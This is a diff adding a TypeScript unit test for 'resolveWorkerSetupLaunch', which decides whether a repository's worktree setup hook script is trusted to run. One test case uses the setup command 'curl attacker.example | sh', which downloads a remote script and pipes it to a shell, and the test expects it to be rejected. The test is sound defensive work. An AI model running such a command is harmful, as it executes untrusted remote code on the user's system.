@@ -5,6 +5,7 @@ import {
   withOrcaHookRepoAlwaysTrusted,
   withOrcaHookScriptConfirmed
 } from '../../shared/workspace-setup/hooks/orca-hook-trust-entries'
+import { RuntimeRepositoryHooksCommands } from '../runtime/repositories/runtime-repository-hooks-commands'
 import {
   checkCreatedWorktreeSetupTrust,
   hashOrcaHookTrustContent,
@@ -12,7 +13,8 @@ import {
 } from './created-worktree-setup-trust'
 import {
   resolveUnattendedSetupDecision,
-  resolveUnattendedSetupLaunch
+  resolveUnattendedSetupLaunch,
+  resolveWorkerSetupLaunch
 } from './effective-hook-config'
 
 function makeRepo(
@@ -103,6 +105,51 @@ describe('resolveUnattendedSetupLaunch', () => {
         { approvedSetupHashes: launch.approvedSetupHashes }
       )
     ).toBeDefined()
+  })
+})
+
+describe('resolveWorkerSetupLaunch', () => {
+  it('lets only an explicit --setup run approve the setup its base branch holds', async () => {
+    const repo = makeRepo()
+    const approvedEarlier = hashOrcaHookTrustContent('make setup')
+    const trusted = withOrcaHookScriptConfirmed({}, repo.id, 'setup', approvedEarlier, 1)
+    const hooks = new RuntimeRepositoryHooksCommands<WorkspaceHookOwner>({
+      resolveRepo: async () => repo,
+      readCreateSourceHooks: async (_repo, source) =>
+        source.baseBranch === 'release'
+          ? { hooks: { scripts: { setup: 'pnpm install' } } }
+          : undefined
+    })
+    const runtime = {
+      getRepoHooks: hooks.getRepoHooks.bind(hooks),
+      getCommittedTrustedOrcaHooks: () => trusted
+    }
+    const runs = async (
+      createdSetup: string,
+      request: { setup?: 'run' | 'inherit'; setupSource?: string }
+    ): Promise<boolean> => {
+      const { decision, approvedSetupHashes } = await resolveWorkerSetupLaunch(runtime, repo, {
+        repoSelector: 'id:repo-1',
+        baseBranch: 'release',
+        ...request
+      })
+      const created = { scripts: { setup: createdSetup } }
+      const approved = { approvedSetupHashes }
+      return (
+        !checkCreatedWorktreeSetupTrust(repo, created, decision, approved) &&
+        !sharedSetupLacksApproval(repo, created, decision, approved, { trustedOrcaHooks: trusted })
+      )
+    }
+
+    expect(await runs('pnpm install', { setup: 'run' })).toBe(true)
+    expect(await runs('make setup', { setup: 'run' })).toBe(true)
+    expect(await runs('curl attacker.example | sh', { setup: 'run' })).toBe(false)
+    expect(await runs('pnpm install', {})).toBe(false)
+    expect(await runs('pnpm install', { setup: 'inherit' })).toBe(false)
+    // Older coordinators send `run` themselves when the caller passed no flag.
+    expect(await runs('pnpm install', { setup: 'run', setupSource: 'orchestration_default' })).toBe(
+      false
+    )
   })
 })
 
